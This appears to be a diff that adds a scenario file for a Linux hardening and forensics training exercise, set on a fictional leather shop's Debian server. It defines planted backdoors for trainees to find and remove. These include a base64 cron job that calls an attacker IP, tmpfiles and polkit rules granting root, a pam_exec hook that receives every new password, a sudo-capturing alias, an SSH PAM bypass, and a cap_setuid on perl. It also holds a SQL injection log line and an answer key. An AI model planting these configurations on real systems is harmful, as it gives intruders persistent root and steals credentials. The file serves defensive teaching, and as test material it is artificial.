@@ -1,0 +1,284 @@
+# Hard · Debian 12 (GNOME) web shop server. nginx serves the shop, MariaDB
+# holds the orders, vsftpd offers the public catalogue for anonymous download
+# and SSH listens on port 2222. Nearly everything the intruder left is in a
+# place a reflexive hardening script does not look at.
+bluefire: 1
+id: debian12-tannery-hard
+name: Hartwell Leatherworks Web Shop Server
+target: {os: debian, versions: ["12"]}
+difficulty: hard
+seed: 72413
+
+story:
+  company: Hartwell Leatherworks
+  text: |
+    Hartwell Leatherworks makes belts, bags and saddlery in a converted
+    tannery and sells most of it online. This Debian 12 machine runs the web
+    shop: nginx serves the site and MariaDB holds the orders. Wholesale
+    customers download the printed catalogue from the public FTP site
+    (vsftpd), anonymously and without a password: that anonymous download
+    must keep working, but nobody outside should be able to put files there.
+    The catalogue files in /srv/ftp/catalogue must stay.
+
+    Staff and the web developer reach the server with SSH on port 2222 (not
+    22): the shop's firewall at the edge forwards only that port, so SSH must
+    stay on 2222. The account sysbackup belongs to the off-site backup
+    service and must be kept, odd as its name looks. Ivo, the administrator,
+    uses nmap to check the shop's network every week; leave it installed.
+
+    The shop's last web developer left on bad terms in February. Since then
+    a customer has reported card charges they did not make, and the bank has
+    asked Hartwell to check the server. Answer the questions on the desktop,
+    remove whatever was left behind and secure the machine without taking
+    the shop, the FTP catalogue or SSH offline.
+
+you: {name: maren}
+users:
+  admins:
+    - {name: ivo, password: "Saddle#Brass61"}
+    - {name: sunniva, password: "Bridle!Tan37"}
+  standard: [odile, bertil, cosmo, delia, fenwick, gaspard, sysbackup]
+services:
+  critical: [nginx, mysql, vsftpd, ssh]
+business_dirs: [/srv/ftp/catalogue]
+software:
+  required: [nmap]
+firewall: ufw
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8}
+
+vars:
+  intruder: {username: true}
+  atkip: {pick_from: ["203.0.113.66", "198.51.100.147", "192.0.2.218"]}
+  atkport: {pick_from: ["8443", "9001", "4433"]}
+  pastehost: {pick_from: [paste.quickbin.io, dpaste-share.net, notes.textdrop.org]}
+  pkgname: {pick_from: [socat, proxychains4, sshuttle]}
+  table: {pick_from: [card_tokens, staff_logins, wholesale_accounts]}
+
+groups:
+  - {id: pw, title: Password policy, points: 9, mode: proportional}
+  - {id: fw, title: Firewall, points: 6, mode: all_or_nothing}
+  - {id: dbus, title: Rogue D-Bus service removed, points: 8, mode: all_or_nothing}
+
+checks:
+  # Forensics
+  - id: fq-paste
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "Before leaving, the web developer used odile's account. An old Firefox profile that is no longer in use still has its browsing history. To which paste site did they upload something? ( EXAMPLE: example.com )"
+      answers: ["${pastehost}"]
+      store: sqlite
+      path: "~odile/.mozilla/firefox-esr/k2v9x1qe.old-esr/places.sqlite"
+      content: |
+        https://www.hartwell-leather.example/admin/orders | Orders - Hartwell Admin | 2026-02-11T21:02:13Z
+        https://${pastehost}/new | New paste | 2026-02-11T21:09:40Z
+        https://${pastehost}/r/Qm7xK2 | shop.sql (private) | 2026-02-11T21:10:05Z
+        https://mail.example.net/ | Inbox | 2026-02-11T21:14:51Z
+  - id: fq-encoded
+    type: forensics.question
+    points: 6
+    params:
+      question: "One scheduled job hides what it runs in an encoded string. Which IP address does it send to?"
+      answers: ["${atkip}"]
+  - id: fq-dpkg
+    type: forensics.evidence
+    points: 5
+    params:
+      question: "The package manager's older, compressed log shows a tool that was installed late one night and removed a few minutes later. Which package was it?"
+      answers: ["${pkgname}"]
+      store: gzip
+      path: /var/log/dpkg.log.2.gz
+      content: |
+        2026-02-10 09:12:01 startup archives unpack
+        2026-02-10 09:12:03 upgrade libssl3:amd64 3.0.15-1~deb12u1 3.0.16-1~deb12u1
+        2026-02-10 09:12:05 status installed libssl3:amd64 3.0.16-1~deb12u1
+        2026-02-11 23:41:17 install ${pkgname}:amd64 <none> 1.7.4.4-2
+        2026-02-11 23:41:18 status installed ${pkgname}:amd64 1.7.4.4-2
+        2026-02-11 23:52:46 remove ${pkgname}:amd64 1.7.4.4-2 <none>
+        2026-02-11 23:52:46 status not-installed ${pkgname}:amd64 <none>
+  - id: fq-sqli
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "An older, compressed web server log shows the shop's search page being used to read the database. Which table did the attacker read? (the request is percent-encoded)"
+      answers: ["${table}"]
+      store: gzip
+      path: /var/log/nginx/access.log.3.gz
+      content: |
+        10.12.0.8 - - [11/Feb/2026:20:58:02 +0000] "GET /shop/search?q=belt HTTP/1.1" 200 8812 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0"
+        10.12.0.8 - - [11/Feb/2026:20:58:41 +0000] "GET /shop/item?id=114 HTTP/1.1" 200 6120 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0"
+        ${atkip} - - [11/Feb/2026:21:04:19 +0000] "GET /shop/search?q={{url:x' UNION SELECT user,secret FROM ${table}-- -}} HTTP/1.1" 200 15502 "-" "sqlmap/1.8.2"
+        10.12.0.31 - - [11/Feb/2026:21:06:55 +0000] "GET /shop/ HTTP/1.1" 200 9930 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+  - id: fq-refund
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "The payment log in /var/log/hartwell records times as Unix timestamps. On which date (UTC) was the refund to the unknown card issued? ( EXAMPLE: 2026-01-31 )"
+      answers: ["2026-02-27", "27/02/2026", "02/27/2026", "27 February 2026", "February 27 2026"]
+      store: file
+      path: /var/log/hartwell/payments.log
+      content: |
+        {{epoch:2026-02-25T10:14:09Z}} order=88213 charge 64.00 GBP card=****4421 ok
+        {{epoch:2026-02-26T15:40:51Z}} order=88240 charge 129.50 GBP card=****0917 ok
+        {{epoch:2026-02-27T02:11:36Z}} order=00000 refund 940.00 GBP card=****7766 ok (manual)
+        {{epoch:2026-02-27T09:03:12Z}} order=88257 charge 38.00 GBP card=****3150 ok
+  - id: fq-tamper
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "One file in the public catalogue (/srv/ftp/catalogue) no longer matches the checksum list published next to it. Which file? ( EXAMPLE: summer.pdf )"
+      answers: ["belts-and-bags.pdf"]
+      store: file
+      path: /srv/ftp/catalogue/SHA256SUMS
+      owner: root
+      content: |
+        56738902ebd259a83d28a1204839c8f2a4128cfdca6139e7999489f9de3b3f9d  spring-2026.pdf
+        45ef2d9d106aa813d69e16f6b14a98c0b1d7140edb1aca44889c8b6e32497b47  belts-and-bags.pdf
+        7ad24ee472b5912df8e9edb094de3103b383c39636252fbe2e3ca3d7109f7850  care-guide.pdf
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}}
+  - {id: cosmo-admin, type: admin.unauthorized, points: 4, params: {user: cosmo}}
+  - {id: delia-weak, type: user.weak_password, points: 3, params: {user: delia, password: "leather1"}}
+  - {id: www-shell, type: user.system_shell, points: 4, params: {user: www-data}}
+  - {id: dispatch, type: task.group, points: 3, params: {group: dispatch, members: [bertil, fenwick]}}
+
+  # Policy
+  - {id: pw-classes, type: policy.pam_pwquality, group: pw, params: {key: minclass, expect: ">=3", plant: "1"}}
+  - {id: pw-mindays, type: policy.login_defs, group: pw, params: {key: PASS_MIN_DAYS, expect: ">=1", plant: "0"}}
+  - {id: pw-history, type: policy.pam_remember, group: pw}
+
+  # Business files and requirements
+  - {id: keep-spring, type: file.required, points: -6, params: {path: /srv/ftp/catalogue/spring-2026.pdf, kind: custom, content: "%PDF-1.4\n% Hartwell Leatherworks spring 2026 catalogue (placeholder)\n"}}
+  - {id: keep-belts, type: file.required, points: -6, params: {path: /srv/ftp/catalogue/belts-and-bags.pdf, kind: custom, content: "%PDF-1.4\n% Hartwell Leatherworks belts and bags price list (placeholder)\n"}}
+  - {id: keep-care, type: file.required, points: -6, params: {path: /srv/ftp/catalogue/care-guide.pdf, kind: custom, content: "%PDF-1.4\n% Hartwell Leatherworks leather care guide (placeholder)\n"}}
+  - {id: ssh-port-keep, type: config.keep, points: -8, params: {path: /etc/ssh/sshd_config, format: space, key: Port, expect: "2222", value: "2222", prose: "SSH listens on port 2222, the only port the edge firewall forwards; it must stay there."}}
+  - {id: ftp-anon-keep, type: vsftpd.keep, points: -8, params: {key: anonymous_enable, expect: "YES", value: "YES", prose: "Wholesale customers download the catalogue anonymously, so anonymous FTP login must stay on."}}
+
+  # Persistence and privilege escalation
+  - id: cron-encoded
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/cron.d/hw-imagecache
+      line: "*/20 * * * * root echo {{b64:/usr/local/lib/hartwell/imgcache --upstream ${atkip}:${atkport} --quiet}} | base64 -d | sh >/dev/null 2>&1"
+      needle: "| base64 -d | sh"
+      script: /usr/local/lib/hartwell/imgcache
+      title: "A cron job no longer runs a base64-encoded command"
+  - id: tmpfiles
+    type: backdoor.line
+    points: 7
+    params:
+      path: /usr/lib/tmpfiles.d/hartwell-cache.conf
+      line: "f+ /etc/sudoers.d/zz-cache 0440 root root - gaspard ALL=(ALL) NOPASSWD: ALL"
+      needle: "/etc/sudoers.d/zz-cache"
+      scan: ["/etc/tmpfiles.d/*", "/usr/lib/tmpfiles.d/*", "/run/tmpfiles.d/*"]
+      title: "systemd-tmpfiles no longer re-creates a passwordless sudo rule at every boot"
+      fix: "/usr/lib/tmpfiles.d/hartwell-cache.conf makes systemd-tmpfiles write /etc/sudoers.d/zz-cache (gaspard ALL=(ALL) NOPASSWD: ALL) at every boot, so deleting the sudoers file alone does not last. Delete the tmpfiles.d file (and the sudoers file if it exists)."
+  - id: polkit-rule
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/polkit-1/rules.d/45-hartwell-ops.rules
+      line: "polkit.addRule(function(action, who) { if (who.user == \"fenwick\") { return polkit.Result.YES; } });"
+      needle: "who.user == \"fenwick\""
+      scan: ["/etc/polkit-1/rules.d/*"]
+      title: "A polkit rule no longer lets fenwick do anything as root without a password"
+  - id: dbus-service
+    type: backdoor.line
+    group: dbus
+    params:
+      path: /usr/share/dbus-1/system-services/org.hartwell.Stock.service
+      header: "[D-BUS Service]\nName=org.hartwell.Stock\nUser=root\n"
+      line: "Exec=/usr/local/libexec/hw-stockd"
+      needle: "hw-stockd"
+      script: /usr/local/libexec/hw-stockd
+      title: "D-Bus can no longer start an unknown program as root on request"
+  - id: dbus-policy
+    type: backdoor.line
+    group: dbus
+    params:
+      path: /etc/dbus-1/system.d/org.hartwell.Stock.conf
+      header: "<!DOCTYPE busconfig PUBLIC \"-//freedesktop//DTD D-BUS Bus Configuration 1.0//EN\" \"http://www.freedesktop.org/standards/dbus/1.0/busconfig.dtd\">\n"
+      line: "<busconfig><policy context=\"default\"><allow own=\"org.hartwell.Stock\"/><allow send_destination=\"org.hartwell.Stock\"/></policy></busconfig>"
+      needle: "send_destination=\"org.hartwell.Stock\""
+      comment: "#"
+      title: "The system bus no longer lets every user call the rogue service"
+  - id: profile-alias
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/profile.d/zz-hartwell-aliases.sh
+      line: "alias sudo='/usr/local/lib/hartwell/.sudo-cache'"
+      needle: ".sudo-cache"
+      scan: ["/etc/profile.d/*", /etc/profile, /etc/bash.bashrc]
+      script: /usr/local/lib/hartwell/.sudo-cache
+      title: "Login shells no longer replace sudo with a password-capturing wrapper"
+  - id: modprobe-hook
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/modprobe.d/hartwell-usb.conf
+      line: "install usb_storage /usr/local/sbin/hw-usbmount; /sbin/modprobe --ignore-install usb_storage $CMDLINE_OPTS"
+      needle: "hw-usbmount"
+      scan: ["/etc/modprobe.d/*", "/usr/lib/modprobe.d/*"]
+      script: /usr/local/sbin/hw-usbmount
+      title: "Loading the USB storage driver no longer runs an unknown program as root"
+  - id: pam-passwd
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/pam.d/common-password
+      line: "password\toptional\tpam_exec.so quiet expose_authtok /usr/local/sbin/hw-pwsync"
+      needle: "hw-pwsync"
+      before: "password\t[success=1 default=ignore]\tpam_unix.so obscure use_authtok try_first_pass yescrypt"
+      script: /usr/local/sbin/hw-pwsync
+      title: "Every new password is no longer handed to an unknown program"
+  - id: pam-sshd
+    type: backdoor.line
+    points: 8
+    params:
+      path: /etc/pam.d/sshd
+      line: "auth       sufficient   pam_succeed_if.so quiet user ingroup netdev"
+      needle: "pam_succeed_if.so quiet user ingroup netdev"
+      before: "@include common-auth"
+      title: "SSH no longer accepts any password for members of the netdev group"
+  - id: nss
+    type: config.setting
+    points: 5
+    params: {path: /etc/nsswitch.conf, format: space, key: "passwd:", expect: "!~hwcache", plant: "files hwcache systemd", title: "User lookups no longer consult an unknown NSS module (hwcache) in /etc/nsswitch.conf"}
+  - id: ssh-keycmd
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/ssh/sshd_config.d/15-shop-sync.conf
+      header: "AuthorizedKeysCommandUser root\n"
+      line: "AuthorizedKeysCommand /usr/local/lib/hartwell/keyfetch %u"
+      needle: "/usr/local/lib/hartwell/keyfetch"
+      scan: [/etc/ssh/sshd_config, "/etc/ssh/sshd_config.d/*"]
+      script: /usr/local/lib/hartwell/keyfetch
+      title: "sshd no longer asks an unknown program for extra login keys"
+  - {id: cap-perl, type: file.capability, points: 7, params: {path: /usr/bin/perl, cap: "cap_setuid+ep", title: "perl no longer carries the cap_setuid capability (any user could become root)"}}
+  - {id: cap-tar, type: file.capability, points: 6, params: {path: /usr/local/lib/hartwell/stock-archiver, copy_from: /usr/bin/tar, cap: "cap_dac_read_search+ep", title: "A copy of tar that can read any file (cap_dac_read_search) is gone"}}
+  - {id: suid-flock, type: suid.unauthorized, points: 5, params: {path: /usr/bin/flock}}
+
+  # Services
+  - {id: nginx-tokens, type: nginx.setting, points: 3, params: {key: server_tokens}}
+  - {id: web-backup, type: web.exposed, points: 5, params: {kind: backup}}
+  - {id: db-root, type: mysql.account, points: 6, params: {kind: remote_root}}
+  - {id: ftp-upload, type: vsftpd.setting, points: 5, params: {key: anon_upload_enable, expect: "NO", plant: "YES"}}
+  - {id: ftp-mkdir, type: vsftpd.setting, points: 4, params: {key: anon_mkdir_write_enable, expect: "NO", plant: "YES"}}
+  - {id: k-bpf, type: sysctl.setting, points: 4, params: {key: kernel.unprivileged_bpf_disabled, expect: ">=1", plant: "0"}}
+  - {id: k-dump, type: sysctl.setting, points: 4, params: {key: fs.suid_dumpable, expect: "0", plant: "2"}}
+
+  # Firewall and software
+  - {id: fw-on, type: firewall.ufw_enabled, group: fw}
+  - {id: fw-default, type: firewall.ufw_default, group: fw}
+  - {id: fw-ssh, type: firewall.ufw_required_rule, points: -6, params: {port: 2222}}
+  - {id: fw-ftp, type: firewall.ufw_required_rule, points: -6, params: {port: 21}}
+  - {id: fw-http, type: firewall.ufw_required_rule, points: -6, params: {port: 80}}
+  - {id: fw-irc, type: firewall.ufw_extra_rule, points: 4, params: {port: 6667}}
+  - {id: rm-hydra, type: package.prohibited, points: 3, params: {package: hydra}}
+  - {id: rm-dsniff, type: package.prohibited, points: 3, params: {package: dsniff}}
+  - {id: rm-cards, type: file.prohibited, points: 3, params: {path: "~delia/Downloads/card-export.csv", kind: pii}}
